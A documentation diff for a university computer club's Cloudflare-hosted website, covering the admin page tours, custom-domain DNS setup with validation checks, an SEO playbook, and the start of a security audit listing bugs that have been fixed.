+| Admin Users | create, roles legend | — | security log |
+| Committee / Events / ID Cards | shared steps | management steps | — |
+
+(Executives cannot reach Committee or ID Cards at all — `guardExecPage`
+bounces them; those scripts just never run for that role.)
+
+### Progress storage
+One localStorage key: **`ndubcc-tour-done`** — a JSON array of page keys
+whose welcome offer was shown (`["dashboard","membership"]`). It is per
+browser, per device, never sent to the server. Replays from the (?)
+button do not touch it.
+
+To see the welcome modal again for a page:
+
+```js
+// DevTools console on the page
+const s = JSON.parse(localStorage.getItem('ndubcc-tour-done') || '[]');
+localStorage.setItem('ndubcc-tour-done', JSON.stringify(s.filter(k => k !== 'membership')));
+location.reload();
+```
+
+## Per-page scripts (12 pages, 43 steps)
+
+Scripts are declarative — selectors resolve at step time, so the scripts
+stay valid while the pages render:
+
+| Page key | Steps spotlight |
+|---|---|
+| `dashboard` | `#statCards`, `#analyticsRow`, `#recentApps`, `#pushCard`, `#adminSidebar` |
+| `committee` | `#committeeFilter`, `#addBtn`, `#genIdBtn` |
+| `highlights` | `#addBtn`, `#postGrid` |
+| `events` | `#catTabs`, `#addBtn`, `#eventGrid` |
+| `membership` | `#statusTabs`, `#memberSearch`, `#groupBatch`, `#exportCsvBtn`, `#exportXlsxBtn`, `#appRows` |
+| `bulkidcard` | 7 steps — the full ID-card generator walkthrough (below) |
+| `checkin` | `#setupBtn, #eventCards`, `#video, #viewDetail`, `#dRows` |
+| `finances` | `#tiles`, `#termSel`, `#budgetPanel`, `#addExpenseBtn`, `#eventMoneyTable`, `#exportBtn` |
+| `messages` | `.table-responsive, .card` |
+| `account` | `#pwForm`, `#googleLinkInfo:not(.d-none), #accRole`, `#emailSettingsRow…` |
+| `users` | `#addBtn`, `#roleLegend`, `#clearSecLogBtn` |
+| `themes` | `#skinGrid`, `#themeToggle` (runtime-injected button — resolves fine at tour time) |
+
+### The Finances tour (`finances`, 6 steps)
+
+The Finances page (`/admin/finances.html`) — the treasurer's module. Income
+is **derived** from RSVP payment ticks and is never typed in; only spending
+is recorded here. Offered on first visit, replayable from the topbar (?)
+button:
+
+1. **Money at a glance** (`#tiles`) — the four live tiles: confirmed income,
+   pending income (submitted TrxIDs awaiting the paid tick), expenses and
+   the net balance, all scoped to the selected term.
+2. **Term selector** (`#termSel`) — pick a "Fall 26"-style term or the
+   all-terms view; everything on the page follows the selection.
+3. **Budgets** (`#budgetPanel`, admins only) — set planned amounts per
+   category with "Set budget"; the bars warn amber at ≥ 90 % (⚠) and turn
+   red past 100 %.
+4. **Record an expense** (`#addExpenseBtn`, admins only) — title, positive
+   amount, date (future dates are rejected by the server), category,
+   source, optional event and a free-text receipt note.
+5. **Event money** (`#eventMoneyTable`) — per-event registrations,
+   confirmed/pending income, expenses and net — the door-duty treasurer
+   view.
+6. **Term report** (`#exportBtn`) — download the Excel `.xlsx` workbook
+   (Event Money, Expense and Budget worksheets) for the semester handover.
+
+How to take it: open **Finances** in the sidebar (first visit shows the
+"Take the tour?" welcome modal — or press the (?) button in the topbar
+anytime), then step with the **→ / ← arrow keys** or the card buttons.
+Each step spotlights its control with a gliding card; **Esc** skips.
+Executives with read-only `finances.view` see the same tour minus the two
+write steps (they're filtered by role automatically).
+
+### The ID-card generator tour (`bulkidcard`, 7 steps)
+
+The ID Cards page gets the most detailed tour because it is the most
+technical flow — card geometry, print settings and selection all matter
+for a correct print run:
+
+1. **Frame the photo** (`#photoTools`) — drag to reposition, scroll/slider
+   to zoom 0.5×–3× inside the fixed orange frame; the photo is never
+   auto-cropped. Save persists per member; unsaved edits survive reloads
+   and auto-save at print time.
+2. **Pick the members** (`#memberList`) — approved members with photo,
+   Student ID and Club ID; tick a checkbox to include a card, click the
+   row to preview it.
+3. **Select all** (`#checkAll`) — one tick includes every member; the
+   count on the Print button follows; the selection is remembered across
+   reloads.
+4. **Print Settings — card size** (`#printSettingsBtn`) — every output
+   page **is** the card: exact **CR80 credit-card size 85.6mm × 54mm**,
+   zero margin (full bleed). Popup properties: Paper = Credit card,
+   Margins = None, Scale = Default, Background graphics = ON, Print area
+   = Actual size.
+5. **Print Settings — output layout** (`#printSettingsBtn`, second step):
+   Single (one PDF per member: front then back) · Interleaved (one merged
+   PDF: Front₁ Back₁ Front₂ …) · Grouped (two merged PDFs: all fronts,
+   then all backs — for print shops). Remembered per browser.
+6. **Print Selected** (`#printSelectedBtn`) — front (page 1) + back
+   (page 2) exactly as previewed, with the verification QR and Club ID on
+   the back.
+7. **The card itself** (`#card`) — front: club header, photo, NAME /
+   PROGRAM / NDUBID / CLUBID, moderator signature; back: club rules plus
+   the verification QR (revoking a card stops its QR verifying instantly).
+
+The same facts are echoed (shorter) on the Committee page's "Committee ID
+cards" step, which opens that page's own generator (portrait CR80, front
++ back).
+
+## Developer guide
+
+### Step schema
+
+```js
+{
+  target: '#memberSearch',        // CSS selector; comma lists = fallbacks, first match wins
+  title: 'Search members',        // card heading
+  text:  'Find anyone by…',       // card body (plain text, auto-escaped)
+  roles: ['admin', 'super_admin'],// OPTIONAL — omit = every role
+  place: 'right',                 // OPTIONAL preferred side: top|bottom|left|right
+  onShow: () => { … },            // OPTIONAL — runs before measuring (see below)
+}
+```
+
+### `onShow` hooks — spotlighting off-canvas / responsive elements
+
+Some targets are not visible until the page is put into a certain state.
+The dashboard's sidebar step is the built-in example: below **992px** the
+sidebar is an **off-canvas drawer** that only exists on screen while the
+hamburger has added `.open`. Its `onShow` opens the drawer (skipping on
+desktop or if already open), `render()` then waits out the ~340 ms slide-in
+before measuring, and the drawer is restored (closed) when the tour moves
+to the next step or stops. Hook errors are swallowed — a broken hook can
+never break the tour.
+
+Use `onShow` for any similar case: open a tab/accordion, reveal a hidden
+panel, scroll a container — anything the target needs on screen first.
+
+Rules the engine enforces:
+
+- **Target must exist and be visible** (`offsetWidth/Height > 0`). Missing or
+  hidden targets are skipped automatically (never a dead tour) — this is how
+  role-hidden buttons and inactive views (e.g. check-in's `#video` while the
+  list view shows) are handled.
+- **Placement falls back** preferred side → bottom → top → right → left,
+  clamped to the viewport. On phones the card is `min(340px, 100vw − 24px)`.
+- Tooltip position is animated by setting the `--x` / `--y` custom
+  properties; the CSS transition does the glide. Scroll/resize re-places
+  everything (listeners attached in `begin()`, removed in `stop()`).
+
+### Adding a tour to a new page
+
+1. **Add a script** to `SCRIPTS` in `admin.js`, keyed by the page's
+   `initAdminChrome('<key>')` argument (that key is what `mount()` receives):
+
+   ```js
+   mypage: [
+     { target: '#mainWidget', title: 'Main widget', text: 'What it does.' },
+     { target: '#adminOnlyBtn', roles: ['admin', 'super_admin'], text: '…' },
+   ],
+   ```
+
+2. **Keep targets real.** Each selector must match something the page
+   renders. Prefer stable `id`s; use a comma-fallback list for elements a
+   role may not see.
+3. **Verify** with `node --check admin/admin.js`, then in the browser:
+   clear the page key from `ndubcc-tour-done`, reload, take the tour once
+   with each role you support. Confirm the spotlight lands on the right
+   element at desktop + phone widths.
+
+### Public API
+
+| Call | Purpose |
+|---|---|
+| `NDUBTour.mount(activePage, user)` | Called by `initAdminChrome()` — injects the styles, adds the (?) button, offers the tour on first visit (700 ms after load). |
+| `NDUBTour.start(pageKey, role, { welcome: false })` | Run a page's tour programmatically; `welcome: false` skips the modal. |
+
+## Accessibility
+
+- `role="dialog"` + `aria-modal` tooltip, `aria-label` announces
+  "Step N of M: <title>" per step, progress dots are `aria-hidden`.
+- Focus moves to the Next button when a tour starts; buttons have visible
+  hover/focus styles.
+- The overlay uses `z-index: 1900` — above page content, below toasts
+  (2000) — and never blocks the highlighted element itself.
+
+## Tuning the overlay (blur / tint)
+
+The frosted-glass dim is one CSS rule inside the `addStyles()` function of
+`NDUBTour` in `admin/admin.js` (search for `ndub-tour__mask{`):
+
+```
+background:        color-mix(in srgb, var(--ink) 18%, transparent)
+backdrop-filter:   blur(3px) saturate(1.05)
+```
+
+| Want | Change |
+|---|---|
+| Darker / lighter dim | the `18%` (0% = pure blur, 100% = solid ink) |
+| Stronger / softer frost | `blur(3px)` (keep it small — the 4 mask panels tile edge-to-edge, big values show seams) |
+| Color punch on the blur | `saturate(1.05)` (1 = none) |
+| Fallback shade on browsers without `backdrop-filter` | nothing needed — the tint alone still dims |
+
+Safari is covered by the duplicated `-webkit-backdrop-filter` on the same
+rule.
+
+## Notes
+
+- The tour never talks to the network: no analytics, no API calls, no
+  server-side config. Everything is local to `admin.js` + localStorage.
+- The welcome modal reuses the shared `showModal()` helper, so it degrades
+  gracefully even if the Bootstrap CDN is blocked.
+- The (?) help button reuses the `theme-toggle` button styling, so it
+  inherits every skin's chrome automatically.
+
+
+<div class="pagebreak"></div>
+
+<a id="source-document-13"></a>
+
+# Source document 13: `docs/13-Domain-Setup.md`
+
+# Custom Domain setup
+
+This guide connects an NDUB-controlled subdomain (recommended example: `computerclub.ndub.edu.bd`) to the existing Cloudflare Pages project `ndubcc`. It does not register a domain, change DNS, or modify the live site by itself.
+
+> A custom hostname may help if a mobile carrier is having trouble with `ndubcc.pages.dev`; it is not guaranteed to fix a carrier route or Cloudflare network issue. Keep `https://ndubcc.pages.dev` working while testing the new hostname.
+
+## Who needs to do what
+
+- **NDUB domain/DNS administrator:** delegate or create the requested subdomain DNS record, and confirm it is allowed by university policy.
+- **Cloudflare Pages administrator:** add the custom hostname to the existing Pages project and verify the deployment/certificate.
+- **NDUBCC site maintainer:** update the hostname-dependent app settings and confirm the website and API on mobile data.
+
+The domain registrar and DNS host may be different organizations. Ask NDUB IT who manages the authoritative DNS for `ndub.edu.bd`; purchasing or owning a domain does not automatically grant access to its DNS records.
+
+## Before starting
+
+1. Obtain written approval to use the exact hostname, for example `computerclub.ndub.edu.bd`.
+2. Confirm that the Pages project is `ndubcc` and that its existing production hostname `ndubcc.pages.dev` works.
+3. Identify who can edit DNS for `ndub.edu.bd` and who can administer the Cloudflare account containing the Pages project.
+4. Agree on a test window and retain `ndubcc.pages.dev` as a fallback.
+5. Do not share Cloudflare account passwords or OAuth client secrets by email/chat. Give each administrator only the access needed for their part.
+
+## Cloudflare Pages side
+
+1. Sign in to the Cloudflare account that owns the Pages project.
+2. Open **Workers & Pages** → select **`ndubcc`** → **Custom domains**.
+3. Select **Set up a domain**, enter the approved full hostname (for example `computerclub.ndub.edu.bd`), and continue.
+4. Follow the Pages wizard. It will either create the DNS record when the zone is managed in this Cloudflare account, or show that the DNS administrator must create the record externally.
+5. If it asks to add a DNS record, copy the exact record values it shows. Do not guess an IP address; Pages normally uses a CNAME target of **`ndubcc.pages.dev`** for this project.
+6. Wait until the Pages **Custom domains** screen reports the hostname as active and Cloudflare has issued its TLS certificate. A DNS record alone is not enough: associate the hostname with the Pages project in this screen.
+7. Keep the old Pages hostname enabled during rollout. Do not create a redirect from it until the new hostname, APIs, login, and mobile access have all passed testing.
+
+Cloudflare’s Pages documentation warns that manually creating only a CNAME without first associating the custom domain in Pages can cause resolution errors (including 522). Use the Pages dashboard association flow first.
+
+## NDUB DNS / domain-provider side
+
+### Recommended: use a subdomain record only
+
+For an approved hostname such as `computerclub.ndub.edu.bd`, request one record for the label `computerclub`. A normal external-DNS configuration is:
+
+| Type | Name / Host | Target / Content | TTL |
+|---|---|---|---|
+| CNAME | `computerclub` | `ndubcc.pages.dev` | Auto or the provider default |
+
+Use the exact target shown in the Cloudflare Pages wizard if it differs. Some DNS panels require the full name `computerclub.ndub.edu.bd`; others append `.ndub.edu.bd` automatically.
+
+- If NDUB manages DNS in the **same Cloudflare account** as the Pages project, let the Pages wizard create the record, then have the DNS administrator verify it.
+- If NDUB manages DNS **outside** that account, the NDUB DNS administrator should add the CNAME at the current DNS provider after Pages asks for it.
+- If NDUB uses another DNS provider, add a standard CNAME there; do not move the whole `ndub.edu.bd` zone to a different DNS provider just for this subdomain.
+- Remove or replace only an existing conflicting record for this exact hostname, and only with the DNS administrator’s approval. Do not delete unrelated university records.
+- Do not change the parent zone’s nameservers, MX records, email records, or root/apex records for this subdomain setup.
+- If Cloudflare reports a certificate/CAA problem, ask NDUB’s DNS administrator to review CAA policy with Cloudflare’s current Pages certificate instructions. Do not remove university CAA records blindly.
+
+### If NDUB IT offers delegated DNS instead
+
+NDUB may delegate a dedicated subdomain to a Cloudflare zone using NS records. This is optional and requires the university DNS administrator and Cloudflare administrator to agree on ownership and operational responsibility. Prefer the single CNAME above when it is supported; do not change authoritative nameservers yourself.
+
+## Application settings to update before announcing the new URL
+
+The app currently has several `ndubcc.pages.dev` assumptions. The code changes should be made and deployed only after NDUB confirms the exact hostname. Keep both hostnames functional during the transition.
+
+1. **Public QR verification links:** change `PUBLIC_BASE_URL` in `Computer-Club/wrangler.toml` / the Cloudflare Pages production environment to `https://computerclub.ndub.edu.bd`. This is used when generating membership QR verification URLs. If setting a production Pages variable in the dashboard, use the appropriate production environment and redeploy. Do not put secrets in `wrangler.toml`.
+2. **API CORS allowlist:** add the exact new origin `https://computerclub.ndub.edu.bd` to the allowed origins in `Computer-Club/functions/api/[[path]].js`. Preserve `https://ndubcc.pages.dev` during transition. Do not solve this by allowing every origin (`*`) or reflecting arbitrary `Origin` values.
+3. **Admin Google Sign-In:** in Google Cloud Console, edit the OAuth client used by `GOOGLE_CLIENT_ID` and add `https://computerclub.ndub.edu.bd` as an authorized JavaScript origin. Keep the old origin while both URLs are supported. Do not rotate or expose the client secret as part of this step unless it is separately known to be compromised.
+4. **Gmail API OAuth callback:** this uses the separate `GMAIL_OAUTH_CLIENT_ID` / `GMAIL_OAUTH_CLIENT_SECRET` configuration. In the Google OAuth client configured for Gmail sending, add the exact URI `https://computerclub.ndub.edu.bd/api/admin/email/google/callback` to its authorized redirect URIs. Keep `https://ndubcc.pages.dev/api/admin/email/google/callback` during transition. Google requires an exact match (scheme, host, path). Do not confuse this Gmail OAuth client with the `GOOGLE_CLIENT_ID` used for admin sign-in.
+5. **Canonical and share URLs:** update canonical URLs, Open Graph/Twitter URLs, JSON-LD URLs, `robots.txt`, `sitemap.xml`, email templates/footers, and visible admin/ID-card website labels to the chosen public hostname where appropriate. These references affect search, sharing, and printed/email links; they are not all required for basic page/API routing.
+6. **Verify other integrations:** check Google OAuth consent/configuration, CAPTCHA/reCAPTCHA/Turnstile (if configured), any allowed-origin lists, push notification settings, and external callback URLs for exact-host restrictions. Do not change URLs that are intended to remain on another system.
+
+A domain migration can affect OAuth callbacks and QR codes even when pages appear to load. Test those specific flows before making the new hostname the primary public link.
+
+## Validation checklist
+
+Run these after Cloudflare reports the domain active and the application settings have been deployed:
+
+```sh
+# DNS lookup (the CNAME may be flattened by a DNS provider)
+dig computerclub.ndub.edu.bd CNAME +short
+
+# HTTP/TLS checks
+curl -sSI https://computerclub.ndub.edu.bd/
+curl -sS -D - -o /dev/null https://computerclub.ndub.edu.bd/api/public/events
+curl -sS -D - -o /dev/null https://computerclub.ndub.edu.bd/api/public/committee
+curl -sS -D - -o /dev/null https://computerclub.ndub.edu.bd/api/public/highlights
+
+# Unauthenticated admin route should remain protected (expected 401)
+curl -i https://computerclub.ndub.edu.bd/api/admin/me
+```
+
+Expected results:
+
+- DNS resolves and TLS certificate is valid for the new hostname.
+- Homepage and static pages load over HTTPS.
+- Public D1-backed feeds return 200 JSON on the custom hostname.
+- Unauthenticated `/api/admin/me` returns 401 (or the same unauthenticated result the application currently returns), not admin data.
+- `/admin/login.html` loads; authorized Google Sign-In works on the new origin.
+- A super-admin can connect Gmail from the new origin and returns to the correct callback.
+- A test QR points to the custom hostname and its verification page/API works.
+- Test from the affected mobile carrier with VPN disabled, on both the homepage and database-backed pages. Compare with Wi-Fi and the old Pages hostname. Record the date, carrier, hostname, HTTP status/error, and whether each API request completed.
+- Repeat after DNS TTL/cache propagation. A browser cache or installed PWA can hide the real network path; test in a private tab or clear only that site’s cached data if necessary.
+
+Do not report the mobile-carrier issue fixed based only on DNS resolution or a desktop test. The relevant evidence is that the same mobile connection can load the new hostname and its `/api/public/*` feeds without VPN.
+
+## Rollback
+
+If the custom hostname fails validation, keep using `https://ndubcc.pages.dev`, fix the failing DNS/certificate/application setting, and retest. Do not remove the old Pages domain or delete DNS records as a first response. If the custom hostname must be detached, remove it through **Workers & Pages → `ndubcc` → Custom domains** and coordinate any associated DNS cleanup with NDUB IT.
+
+## Official Cloudflare references
+
+- [Cloudflare Pages custom domains](https://developers.cloudflare.com/pages/configuration/custom-domains/)
+- [Cloudflare DNS records](https://developers.cloudflare.com/dns/manage-dns-records/)
+- [Cloudflare Pages preview deployments and access controls](https://developers.cloudflare.com/pages/configuration/preview-deployments/)
+
+
+<div class="pagebreak"></div>
+
+<a id="source-document-14"></a>
+
+# Source document 14: `docs/14-SEO-Guide.md`
+
+# NDUBCC SEO Guide — Get Ranked on Google
+
+The exact playbook for the NDUBCC website. Everything technical that could be
+done **in code has already been done** (§1). §2–§4 are the **manual steps only
+you can do** (they need Google accounts). §5 is the honest truth about what
+"coming #1 on Google" actually takes.
+
+---
+
+## 1. ✅ Already implemented in the codebase (this deploy)
+
+| Item | Status |
+|---|---|
+| **sitemap.xml** | Expanded from 12 → **27 URLs**: all main pages + all 16 program pages (CSE FEST 26 incl. IUPC, seminars, activities, picnic) with `lastmod`, `changefreq`, `priority`. Valid XML. |
+| **robots.txt** | Already correct: blocks `/admin/`, `/api/`, points crawlers to the sitemap. |
+| **Keywords meta** | Added to the 8 main pages (index, about, events, highlights, committee, joinnow, contact, registration) targeting: *NDUB Computer Club, NDUBCC, Notre Dame University Bangladesh computer club, NDUB CSE club, CSE FEST, IUPC, programming contest Bangladesh, join computer club Dhaka…* |
+| **Meta descriptions** | Rewritten on index + events + joinnow to be keyword-rich, 150–160 chars, with a call-to-action. |
+| **Structured data (JSON-LD)** | `Organization` enriched: founding date (2017), Dhaka address, parent university, alternate names. `WebSite` + **SearchAction** (sitelinks search box eligible). |
+| **Image alt text** | Fixed 2 broken empty `alt` attributes on index.html (club logo + CSE FEST poster) with descriptive, keyword-bearing text. |
+| **Robots meta** | `index, follow, max-image-preview:large` on the homepage (big preview thumbnails in Discover/Images). |
+| **Already in place from earlier** | canonical URLs, Open Graph + Twitter cards, 2× JSON-LD on the homepage, semantic `<h1>/<h2>` headings, mobile responsive, HTTPS, PWA. |
+
+**Not done in code (needs your decision/content):** a custom domain
+(ndubcc.pages.dev is a subdomain — see §5.4), blog-style content, backlink
+outreach — see §5.
+
+---
+
+## 2. Submit to Google Search Console (do this first — ~15 minutes)
+
+1. Open **https://search.google.com/search-console** and sign in with a Google
+   account (use the club's/owner's account).
+2. Click **"Add property"** → choose **"URL prefix"** → enter
+   `https://ndubcc.pages.dev` exactly.
+3. **Verify ownership** — pick one of these methods:
+   - **HTML file (easiest with this repo):** Google gives you a file like
+     `google1234ab5678c9d0e.html`. Save it into `Computer-Club/` (deploy root),
+     commit, push, wait ~2 min for the Pages deploy, then click **Verify** in
+     Search Console. *(Do NOT rename it. Keep the file in the repo forever —
+     removing it un-verifies the property.)*
+   - **HTML meta tag:** Google gives you a `<meta name="google-site-verification" content="…">`
+     tag — paste it into `Computer-Club/index.html` (and ideally every page)
+     inside `<head>`, push, then Verify.
+   - **Google Analytics:** if you later add GA4 with the same Google account,
+     verification is automatic.
+4. Once verified, open **Sitemaps** (left menu) → enter `sitemap.xml` → **Submit**.
+   Status should become "Success" (Google then takes days–weeks to actually index).
+5. **Request indexing for the key pages:** use the **URL Inspection** tool (top
+   search bar) → paste `https://ndubcc.pages.dev/` → **Request Indexing**.
+   Repeat for `/events.html`, `/joinnow.html`, `/programs/fest/cse-fest-26/`.
+   This queues them for crawling within days instead of weeks.
+6. Also submit the same sitemap to **Bing Webmaster Tools**
+   (https://www.bing.com/webmasters) — it powers Bing/DuckDuckGo/Yahoo and even
+   helps Google discover. It can import your site straight from Search Console.
+
+> ⚠️ Don't confuse properties: `ndubcc.pages.dev` and any future custom domain
+> (e.g. `ndubcc.com`) are **separate** Search Console properties. Verify both,
+> and when you get the custom domain, set it as the canonical one (§5.4).
+
+---
+
+## 3. After verification — what to check monthly (5 min)
+
+- **Coverage / Pages report:** any "Not indexed" URLs + reasons (noindex,
+  404, duplicate). Fix or `Request Indexing` the important ones.
+- **Performance report:** which **queries** people used to find you, your
+  average position, click-through rate. This tells you which keywords you're
+  close on (position 5–15 is "low-hanging fruit" — improve those pages).
+- **Core Web Vitals:** your scores should be green (the site is lightweight;
+  the CDN fonts and Chart.js are the only external loads).
+- **Sitemap status:** submitted vs discovered vs indexed counts.
+
+---
+
+## 4. Other free submissions (optional but cheap)
+
+| Where | Why | Link |
+|---|---|---|
+| Bing Webmaster Tools | Powers Bing/DuckDuckGo/Yahoo; imports GSC data | bing.com/webmasters |
+| Google Business Profile | If the club has a physical room/office — local "computer club near me" searches | business.google.com |
+| Facebook page → website link | Social signals + a backlink from facebook.com | already linked ✅ |
+| University website | Ask NDUB's official site to link to ndubcc.pages.dev — the single most valuable backlink available to you | — |
+
+---
+
+## 5. The honest truth about ranking #1
+
+Google ranks pages by **relevance + authority**. The technical SEO above gets
+you *indexed and eligible*; here is what actually moves rankings:
+
+### 5.1 The keyword reality (be specific, win faster)
+You will **not** outrank ` naukri.com`-style giants for "computer club" — and you
+don't need to. Target long-tail, intent-rich phrases where you can genuinely be #1:
+
+- ✅ Realistic & already targeted: "NDUB computer club", "NDUBCC", "Notre Dame
+  University Bangladesh computer club", "NDUB CSE FEST", "NDUB IUPC", "join
+  NDUBCC"
+- ✅ Winnable soon: "CSE fest Bangladesh 2026 university", "programming contest
+  for NDUB students", "computer club at Motijheel Dhaka"
+- ❌ Not realistic (yet): "computer club", "programming contest", "CSE fest"
+
+The brand terms ("NDUBCC" etc.) should reach #1 within weeks of indexing since
+nobody else competes for them.
+
+### 5.2 Content is the #1 ranking factor you control
+- **Write recap posts** in Admin → Highlights after every event: "IUPC 2026 —
+  results, photos, winners" (Google loves fresh, specific content; participants
+  Google the event name afterwards → you get the traffic).
+- Each program page already has its own URL + title — keep them that way
+  (one topic = one page).
+- Use the exact phrases people search in headings and first paragraphs
+  (e.g. "inter university programming contest" in the IUPC page copy).
+
+### 5.3 Backlinks = authority
+Rankings without backlinks plateau fast. In order of value/ease:
+1. **ndub.edu.bd** — ask the university to link to the club site (a .edu.bd
+   link is gold for a club site).
+2. **Facebook events/posts** linking to event pages (already partially done).
+3. Partner clubs (e.g. St. Joseph IT Club — you already collaborated on Crack
+   The Code) — exchange links.
+4. Local tech-community listings / dev-blog write-ups of your fest.
+
+### 5.4 Get a custom domain (strongly recommended)
+`ndubcc.pages.dev` works, but:
+- A memorable domain (`ndubcc.org` / `ndubcc.com`, ~$10/yr from Cloudflare
+  Registrar at cost) is easier to brand, share and rank.
+- After switching: update `PUBLIC_BASE_URL` in wrangler.toml + all canonical/OG
+  tags + sitemap (one file each), re-verify the new property in Search Console,
+  and keep the pages.dev property too (301s: Cloudflare Pages custom domains
+  redirect automatically).
+
+### 5.5 Keep the technical hygiene
+- Every page keeps its canonical + OG tags when you edit.
+- New program page → add it to `sitemap.xml` (one `<url>` line).
+- Keep the site fast: don't add heavy scripts; images already lazy-load.
+- HTTPS is on; never break it.
+
+---
+
+## 6. TL;DR checklist
+
+- [x] Verify `https://ndubcc.pages.dev` in Google Search Console (HTML file method)
+- [x] Submit `sitemap.xml` in Search Console
+- [x] Request indexing for `/`, `/events.html`, `/joinnow.html`, CSE FEST page
+- [ ] Import the property into Bing Webmaster Tools
+- [ ] Ask ndub.edu.bd for a link from the university site
+- [x] Post a recap highlight after every event (fresh content)
+- [ ] (Recommended) Buy `ndubcc.org`/`.com` and point it at the Pages project
+- [ ] Check Search Console Performance monthly; improve pages sitting at position 5–15
+
+*Everything in §1 is already live in the code — push to deploy it.*
+
+
+<div class="pagebreak"></div>
+
+<a id="source-document-15"></a>
+
+# Source document 15: `docs/SECURITY-AUDIT-2026-10-10.md`
+
+# Final Security & Performance Audit
+
+**Audit date:** 2026-10-09 · **Scope:** full site (Computer-Club/): Cloudflare Pages Functions API (`functions/api/[[path]].js`), shared libs (`functions/lib/`), D1 schema + migrations, all public pages, all admin pages, service workers, `_headers`, `_middleware.js`, `wrangler.toml`.
+
+This is the FINAL consolidated review. It covers (1) every system added to the site to date, (2) all bugs found in this pass **and already fixed**, (3) the slow-application diagnosis, and (4) the residual risk list.
+
+---
+
+## 1. Systems reviewed (complete inventory)
+
+| # | System | Files | Status |
+|---|--------|-------|--------|
+| 1 | Admin auth (password + Google sign-in + session cookies) | `functions/api/[[path]].js`, `admin/login.html` | ✅ audited |
+| 2 | Passwordless admin activation + forgot-password email-OTP reset | same | ✅ audited |
+| 3 | Granular Executive RBAC (28 permission keys, execGate) | `migrations/2026-10-08-*.sql`, `execGate`/`hasPerm` in API | ✅ audited |
+| 4 | Security audit log (SEC-015) + undo-by-default rate limiter (SEC-006) | `security_log`, `rate_limits` tables | ✅ audited |
+| 5 | Membership applications (joinnow) + batch/program normalization | `joinnow.html`, `POST /api/membership`, `2026-10-09-batch-program-normalization.sql` | ✅ audited |
+| 6 | Member approval, offline fee bookkeeping, ID-card generation & QR verification | `membership*`, `membership_verifications`, `verify.html` | ✅ audited |
+| 7 | Member self-service data deletion (email OTP gate) | `/api/membership/me/delete-*` | ✅ audited — **bug fixed below** |
+| 8 | Graduated-member cleanup (cron Worker + admin manual run) | `lib/cleanup.js`, `cleanup_log` | ✅ audited |
+| 9 | Events, gallery, RSVP booking (member + guest forms) | `events`, `event_rsvps` | ✅ audited |
+| 10 | Door check-in scanner (QR + manual + walk-ins, BD-time scan window) | `/api/admin/events/:id/checkin` | ✅ audited |
+| 11 | Payment capture, TrxID duplicate-fraud guard, refund flow | `pay_txn` checks, refund columns | ✅ audited |
+| 12 | Gmail API email system (OAuth, templates, log, dedup) | `lib/gmail.js`, `app_config`, `email_log` | ✅ audited |
+| 13 | Certificate generator (template upload, PDF gen, mail) | `certificate_*` routes | ✅ audited |
+| 14 | Committee manager + committee/bulk ID cards | `committee` routes, `admin/committee.html` | ✅ audited |
+| 15 | Contact messages inbox + admin web-push notifications | `contact_messages`, `push_subscriptions`, `lib/webpush.js` | ✅ audited |
+| 16 | Dashboard analytics (`/api/admin/stats`), rsvp-summary | aggregate feeds | ✅ audited |
+| 17 | PWA/cache layer (public + admin service workers, `_headers`, `_middleware.js`) | `sw.js`, `admin/admin-sw.js` | ✅ audited |
+| 18 | Public R2 file proxy + internal-file blocking (SEC-001) | `/api/files`, `functions/_middleware.js` | ✅ audited |
+
+---
+
+## 2. Bugs found in this audit — **and fixed**
+
+### BUG-A (crash / 500): member self-service deletion endpoint threw `ReferenceError`
+`POST /api/membership/me/delete-request` called `sendTemplatedEmail({..., subject, html, text})` with **undefined variables** — it crashed every request **after the OTP send**, leaving a poisoned `email_log` pending row behind (the unique partial index then made *all later* delete requests fail forever with "another send is already in progress").
+**Fix:** replaced `subject, html, text` with the real returned values `msg.subject, msg.html, msg.text`. Members can now delete their own data; the token poison clears too since the code asserted inside the same try/catch.
+
+### BUG-B (race / data consistency): forgot-password double-persisted the OTP
+`POST /api/admin/forgot-password` executed the `UPDATE users SET reset_otp_hash = ? …` statement **twice** (one copy before the skip-check, one after). A skipped send (duplicate-request race) still overwrote the stored OTP hash with a code whose email never went out → user could never log in; a mid-flight crash could store the OTP before the email.
+**Fix:** removed the first duplicate UPDATE; the persist now runs only after the send succeeds.
+
+### BUG-C (broken RSVP query): `rsvpRowId` referenced a non-existent variable
+The RSVP booking handler's question-answers step referenced `rsvpRowId`, which was never declared in this code path. Any booking with registration questions threw a `ReferenceError` at line ~4085 → **"Something went wrong" on the member/guest booking modal** after the RSVP row was *already inserted* (the booking got recorded with unanswered questions but the submitter saw a failure and typically retried, creating confusion).
+**Fix:** `rsvpRow` is loaded right after the INSERT/re-register (`SELECT id, email, club_id, status …`), and `rsvpRowId`/`newRsvpId` are derived from it. One extra indexed lookup replaces the previous "SELECT id … ORDER BY id DESC LIMIT 1" heuristic.
+
+### BUG-D (perf / circular re-query): duplicate capacity count on the booking path
+`POST /api/events/<slug>/rsvp` ran the same `SELECT COUNT(*) … status IN ('confirmed','walkin')` query **twice** (capacity check + the "you are #N of M" message). The fix computes the count once, reuses it for the capacity gate and adds +1 for the newly-created row in the reply.
+**Effect:** one fewer D1 round-trip on the site's hottest public form.
+
+### BUG-E (perf / door scanner latency): check-in INSERT + head count were two sequential round-trips
+`POST /api/admin/events/<id>/checkin` did INSERT → await → COUNT(DISTINCT …) → await → (optional UPDATE events). The INSERT and the count now travel in **one `db.batch()`** (single network hop) and the capacity-check count is reused for walk-ins.
+**Effect:** ~30–80 ms faster per scan; materially better during rush-hour door scanning of hundreds of members.
+
+### BUG-F (consistency): re-used cancelled RSVP row was not atomic with its email-log cleanup
+Re-registration after cancellation previously did UPDATE row → DELETE email-log in two separate statements — a crash in between left a stale email-log row that made the *new* booking's confirmation email silently skipped.
+**Fix:** both statements moved into a single `db.batch()`, atomic in D1.
+
+### BUG-G (guest data hygiene): guest RSVP pogram/batch stored raw
+The guest booking form previously stored whatever free text the guest typed into "Program" (e.g. `"cse"`, `"CSE"`, `"Computer Science and Engineering"`) verbatim into `event_rsvps.program`, and raw `batch` into the sheet/CSV.
+**Fix:** guest rows now receive the canonical program `"B.Sc. in CSE"` and `normalizeBatch()` (the same normalizer the join form and `POST /api/membership` use, so `"cse-20"`, `"CSE 20"`, `"CSE-2020"` all land as `"CSE-20"` even when a user bypasses the front-end).
+
+The related **batch/program normalization work was already completed before this audit** and is verified here:
+* `joinnow.html` sends `program=B.Sc. in CSE` and `normalizeBatch(batch)`; the server re-normalizes both (`POST /api/membership`).
+* `2026-10-09-batch-program-normalization.sql` back-fills existing rows (preserve-year strategy for `CSe20`-style legacy values, then CHECK constraints; the DB itself is the final backstop).
+
+### BUG-H (duplicate block removed; cleanup)
